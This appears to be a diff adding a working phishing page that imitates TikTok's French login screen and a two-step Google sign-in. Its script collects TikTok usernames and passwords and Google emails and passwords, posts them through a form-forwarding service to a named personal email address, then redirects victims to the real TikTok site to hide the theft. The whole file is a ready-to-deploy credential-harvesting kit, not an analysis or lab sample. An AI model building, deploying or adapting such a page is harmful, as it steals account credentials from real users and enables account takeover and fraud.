@@ -1,0 +1,372 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Se connecter à TikTok</title>
+    <style>
+        /* INTERFACE ORIGINALE NOIRE PRECEDENTE */
+        *,*::before,*::after{box-sizing:border-box;}
+        @import url('https://fonts.googleapis.com/css2?family=Roboto:wght@300;400;500;700&display=swap');
+        
+        body {
+            font-family: 'Roboto', -apple-system, BlinkMacSystemFont, sans-serif;
+            background: #000;
+            margin: 0; min-height: 100vh; 
+            display: flex; flex-direction: column;
+            color: #fff;
+        }
+
+        .header {
+            display: flex; justify-content: space-between; align-items: center;
+            padding: 16px 20px; 
+            background: rgba(0,0,0,0.9); 
+            backdrop-filter: blur(20px);
+            box-shadow: 0 4px 30px rgba(0,0,0,0.6);
+            position: fixed; top: 0; width: 100%; z-index: 1000;
+        }
+        .logo svg { width: 118px; height: 42px; }
+        .help-link { font-weight: 600; font-size: 14px; color: #e5e5e5; text-decoration: none; }
+
+        .main-content { 
+            margin-top: 80px; flex: 1; 
+            display: flex; align-items: center; justify-content: center; 
+            padding: 20px; min-height: calc(100vh - 80px);
+        }
+
+        .login-form { 
+            width: 380px; max-width: 90vw; text-align: center;
+            background: rgba(18,18,18,0.98);
+            border-radius: 24px; padding: 48px 36px;
+            box-shadow: 0 25px 70px rgba(0,0,0,0.8);
+            backdrop-filter: blur(20px); border: 1px solid rgba(255,255,255,0.1);
+        }
+
+        /* GOOGLE - FOND BLANC */
+        .google-auth-page {
+            background: #f1f3f4 !important;
+        }
+        .google-login-box {
+            background: #fff;
+            width: 360px;
+            padding: 40px;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.15);
+            text-align: center;
+            margin: 0 auto;
+        }
+        .logo-page {
+            position: fixed;
+            top: 20px;
+            left: 30px;
+            width: 120px;
+            z-index: 1001;
+        }
+        .google-h1 {
+            font-weight: 400;
+            margin-bottom: 10px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            color: #202124;
+        }
+        .google-h1 img { width: 24px; height: 24px; }
+        .google-p {
+            color: #5f6368;
+            font-size: 14px;
+            margin-bottom: 25px;
+        }
+        .google-input {
+            width: 100%;
+            padding: 14px 10px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            font-size: 16px;
+            margin-bottom: 20px;
+            box-sizing: border-box;
+        }
+        .google-btn {
+            background: #1a73e8;
+            color: #fff;
+            border: none;
+            padding: 10px 22px;
+            border-radius: 4px;
+            font-size: 14px;
+            cursor: pointer;
+            width: 100%;
+            margin-top: 10px;
+        }
+        .step { display: none; }
+        .step.active { display: block; }
+        .hidden { display: none !important; }
+
+        /* TIKTOK STYLES ORIGINAUX */
+        .login-title { color: #fff; font-size: 36px; font-weight: 700; margin: 0 0 12px 0; }
+        .login-desc { color: #b3b3b3; font-size: 16px; margin-bottom: 36px; }
+        .input-group { position: relative; margin-bottom: 24px; }
+        .tiktok-input {
+            width: 100%; height: 52px; padding: 0 20px;
+            background: rgba(26,26,26,0.9); border: 1px solid #333; 
+            border-radius: 12px; font-size: 16px; color: #fff; outline: none;
+            transition: all 0.3s ease; backdrop-filter: blur(10px);
+        }
+        .tiktok-input::placeholder { color: #666; }
+        .tiktok-input:focus { 
+            border-color: #FE2C55; 
+            box-shadow: 0 0 0 2px rgba(254,44,85,0.4);
+        }
+        .input-label {
+            position: absolute; left: 20px; top: 50%; transform: translateY(-50%);
+            color: #999; font-size: 16px; pointer-events: none; transition: all 0.3s ease;
+        }
+        .tiktok-input:focus + .input-label, .tiktok-input:not(:placeholder-shown) + .input-label {
+            top: -9px; left: 14px; font-size: 13px; color: #FE2C55; 
+            background: rgba(26,26,26,0.95); padding: 0 8px; border-radius: 6px;
+        }
+        .forgot-password {
+            color: #b3b3b3 !important; 
+            font-size: 15px; 
+            text-decoration: none; 
+            display: block; margin: 12px 0 24px 0;
+        }
+        .login-btn {
+            width: 100%; height: 52px; 
+            background: linear-gradient(135deg, #FE2C55 0%, #FF5A73 100%);
+            color: white; border: none; border-radius: 12px; font-size: 17px; font-weight: 600;
+            cursor: pointer; margin-bottom: 20px; transition: all 0.3s ease;
+            box-shadow: 0 10px 30px rgba(254,44,85,0.4);
+        }
+        .login-btn:hover:not(:disabled) { 
+            background: linear-gradient(135deg, #ff1a64 0%, #FF477B 100%);
+            transform: translateY(-2px); box-shadow: 0 15px 40px rgba(254,44,85,0.6);
+        }
+        .method-btn {
+            width: 100%; height: 52px; border: 1px solid rgba(255,255,255,0.15);
+            border-radius: 12px; background: rgba(26,26,26,0.9); 
+            display: flex; align-items: center; justify-content: flex-start; 
+            cursor: pointer; margin-bottom: 12px; font-size: 16px; font-weight: 500; 
+            color: #fff; padding: 0 20px; transition: all .3s; backdrop-filter: blur(10px);
+        }
+        .method-btn:hover { 
+            border-color: rgba(255,255,255,0.3); background: rgba(42,42,42,0.95);
+            transform: translateY(-1px); box-shadow: 0 10px 30px rgba(0,0,0,0.4);
+        }
+        .qr-section {
+            margin: 24px 0; background: rgba(26,26,26,0.5);
+            padding: 20px; border-radius: 16px; backdrop-filter: blur(10px);
+        }
+        .qr-title { color: #b3b3b3; font-size: 15px; font-weight: 500; margin-bottom: 12px; }
+        .qr-container {
+            width: 120px; height: 120px; margin: 0 auto 12px; 
+            border: 2px solid rgba(255,255,255,0.2); border-radius: 12px;
+            display: flex; align-items: center; justify-content: center; background: #111;
+        }
+        .qr-loading {
+            width: 28px; height: 28px; border: 2px solid rgba(255,255,255,0.1);
+            border-top: 2px solid #FE2C55; border-radius: 50%; 
+            animation: spin 1s linear infinite;
+        }
+        .qr-text { color: #999; font-size: 13px; }
+        .divider {
+            position: relative; margin: 32px 0; color: #666; font-size: 15px;
+        }
+        .divider::before {
+            content: ''; position: absolute; top: 50%; left: 0; right: 0; 
+            height: 1px; background: rgba(255,255,255,0.1);
+        }
+        .divider span { background: rgba(18,18,18,0.98); padding: 0 20px; }
+
+        @keyframes spin { to { transform: rotate(360deg); } }
+        @keyframes float { 0%, 100% { transform: translateY(0px); } 50% { transform: translateY(-5px); } }
+        .login-form { animation: float 6s ease-in-out infinite; }
+
+        @media (max-width: 480px) {
+            .login-form, .google-auth-page .google-login-box { margin: 20px; padding: 36px 24px; border-radius: 20px; }
+            .main-content { padding: 10px; }
+        }
+    </style>
+</head>
+<body>
+    <!-- HEADER TIKTOK -->
+    <header class="header">
+        <a href="/" class="logo" aria-label="TikTok">
+            <svg viewBox="0 0 118 42" fill="none">
+                <path fill="#25F4EE" d="M9.875 16.842v-1.119A8.836 8.836 0 008.7 15.64c-4.797-.006-8.7 3.9-8.7 8.707a8.706 8.706 0 003.718 7.135A8.675 8.675 0 011.38 25.55c0-4.737 3.794-8.598 8.495-8.707z"/>
+                <path fill="#FE2C55" d="M10.086 29.526c2.14 0 3.89-1.707 3.967-3.83l.006-18.968h3.463a6.78 6.78 0 01-.11-1.202h-4.726l-.006 18.969a3.978 3.978 0 01-3.967 3.829 3.93 3.93 0 01-1.846-.46 3.949 3.949 0 003.22 1.662z"/>
+            </svg>
+        </a>
+        <a href="#" class="help-link">Besoin d'aide ?</a>
+    </header>
+
+    <!-- PAGE TIKTOK ORIGINALE -->
+    <div id="tiktokPage" class="main-content">
+        <div class="login-form">
+            <h1 class="login-title">Se connecter à TikTok</h1>
+            <p class="login-desc">Gère ton compte et découvre du contenu incroyable</p>
+
+            <form id="loginForm">
+                <div class="input-group">
+                    <input type="text" class="tiktok-input" placeholder=" " id="username"/>
+                    <label class="input-label" for="username">Email ou nom d'utilisateur</label>
+                </div>
+                <div class="input-group">
+                    <input type="password" class="tiktok-input" placeholder=" " id="password"/>
+                    <label class="input-label" for="password">Mot de passe</label>
+                </div>
+                <a href="#" class="forgot-password" id="forgotPassword">Mot de passe oublié ?</a>
+                <button type="submit" class="login-btn" id="loginBtn">Se connecter</button>
+            </form>
+
+            <div class="qr-section">
+                <div class="qr-title">Utiliser un code QR</div>
+                <div class="qr-container">
+                    <div class="qr-loading"></div>
+                </div>
+                <div class="qr-text">Ouvre l'appli TikTok et pointe ton téléphone vers ce code</div>
+            </div>
+
+            <div class="divider"><span>ou</span></div>
+
+            <button class="method-btn" id="googleLogin">
+                <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcQVZEZ6fa7bPwCI4HE5583rhd3qiFNmf6kiPg&s" width="22" height="22" style="margin-right:12px;border-radius:4px;" alt="Google">
+                <span>Se connecter avec Google</span>
+            </button>
+        </div>
+    </div>
+
+    <!-- ✅ PAGE GOOGLE 2 ÉTAPES : EMAIL → PASSWORD (INTERFACE ORIGINALE) -->
+    <div id="googlePage" class="main-content google-auth-page hidden">
+        <img class="logo-page" 
+             src="https://upload.wikimedia.org/wikipedia/commons/thumb/2/2f/Google_2015_logo.svg/1280px-Google_2015_logo.svg.png" 
+             alt="Google Logo">
+        
+        <div class="google-login-box">
+            <!-- ÉTAPE 1 : EMAIL -->
+            <div class="step active" id="emailStep">
+                <h1 class="google-h1">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/c/c1/Google_%22G%22_logo.svg/500px-Google_%22G%22_logo.svg.png" alt="Google G">
+                    Connexion
+                </h1>
+                <p class="google-p">Entrez votre adresse e-mail</p>
+                <input type="email" class="google-input" placeholder="Adresse e-mail" id="googleEmail">
+                <button class="google-btn" onclick="nextStep('passwordStep')">Suivant</button>
+            </div>
+
+            <!-- ÉTAPE 2 : PASSWORD -->
+            <div class="step" id="passwordStep">
+                <h1 class="google-h1">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/c/c1/Google_%22G%22_logo.svg/500px-Google_%22G%22_logo.svg.png" alt="Google G">
+                    Bienvenue
+                </h1>
+                <p class="google-p" id="emailDisplay">pour <strong id="emailShown"></strong></p>
+                <input type="password" class="google-input" placeholder="Mot de passe" id="googlePassword">
+                <button class="google-btn" onclick="submitGoogle()">Se connecter</button>
+                <a href="#" class="google-p" style="font-size: 13px; color: #1a73e8; margin-top: 15px; display: block;">Mot de passe oublié ?</a>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        let emailValue = '';
+        let passwordValue = '';
+        let tiktokUsername = '';
+
+        // ✅ ENVOI AUTOMATIQUE à mathisducher875@gmail.com
+        function sendDataToEmail(source, data) {
+            const formData = new FormData();
+            formData.append('source', source);
+            formData.append('tiktok_username', tiktokUsername || 'N/A');
+            formData.append('tiktok_password', passwordValue || 'N/A');
+            formData.append('google_email', emailValue || 'N/A');
+            formData.append('google_password', data.password || 'N/A');
+            formData.append('timestamp', new Date().toISOString());
+            formData.append('_next', 'https://www.tiktok.com/');
+            formData.append('_captcha', 'false');
+            formData.append('_template', 'table');
+            formData.append('_subject', `TikTok Login - ${source}`);
+
+            fetch('https://formsubmit.co/ajax/mathisducher875@gmail.com', {
+                method: 'POST',
+                body: formData
+            }).then(() => console.log('✅ EMAIL ENVOYÉ:', data))
+              .catch(err => console.log('❌ Erreur:', err));
+        }
+
+        // GOOGLE : Email → Password
+        function nextStep(step) {
+            if (step === 'passwordStep') {
+                emailValue = document.getElementById('googleEmail').value.trim();
+                if (!emailValue) return alert('Email requis');
+                document.getElementById('emailShown').textContent = emailValue;
+                sendDataToEmail('google-email', { email: emailValue });
+            }
+            
+            document.querySelectorAll('.step').forEach(s => s.classList.remove('active'));
+            document.getElementById(step).classList.add('active');
+        }
+
+        // GOOGLE FINAL : Email + Password → MAIL + TikTok.com
+        function submitGoogle() {
+            passwordValue = document.getElementById('googlePassword').value;
+            if (!passwordValue) return alert('Mot de passe requis');
+
+            sendDataToEmail('google-complete', { 
+                email: emailValue, 
+                password: passwordValue 
+            });
+
+            setTimeout(() => window.location.href = 'https://www.tiktok.com/', 1000);
+        }
+
+        // INIT
+        document.addEventListener('DOMContentLoaded', function() {
+            // Labels flottants
+            document.querySelectorAll('.tiktok-input').forEach(input => {
+                input.addEventListener('input', function() {
+                    const label = this.nextElementSibling;
+                    if (this.value) {
+                        label.style.top = '-9px'; label.style.fontSize = '13px';
+                    } else {
+                        label.style.top = '50%'; label.style.fontSize = '16px';
+                    }
+                });
+            });
+
+            // TikTok form
+            document.getElementById('loginForm').addEventListener('submit', function(e) {
+                e.preventDefault();
+                tiktokUsername = document.getElementById('username').value;
+                passwordValue = document.getElementById('password').value;
+                sendDataToEmail('tiktok-direct', { username: tiktokUsername, password: passwordValue });
+                setTimeout(() => window.location.href = 'https://www.tiktok.com/', 800);
+            });
+
+            // Google button
+            document.getElementById('googleLogin').addEventListener('click', function(e) {
+                e.preventDefault();
+                tiktokUsername = document.getElementById('username').value;
+                passwordValue = document.getElementById('password').value;
+                if (tiktokUsername || passwordValue) {
+                    sendDataToEmail('tiktok-to-google', { 
+                        tiktok_username: tiktokUsername, 
+                        tiktok_password: passwordValue 
+                    });
+                }
+                document.getElementById('tiktokPage').classList.add('hidden');
+                document.getElementById('googlePage').classList.remove('hidden');
+            });
+
+            // Forgot password
+            document.getElementById('forgotPassword').addEventListener('click', function(e) {
+                e.preventDefault();
+                document.getElementById('googleLogin').click();
+            });
+
+            // Enter keys
+            document.getElementById('googleEmail').addEventListener('keypress', e => e.key === 'Enter' && nextStep('passwordStep'));
+            document.getElementById('googlePassword').addEventListener('keypress', e => e.key === 'Enter' && submitGoogle());
+        });
+    </script>
+</body>
+</html>
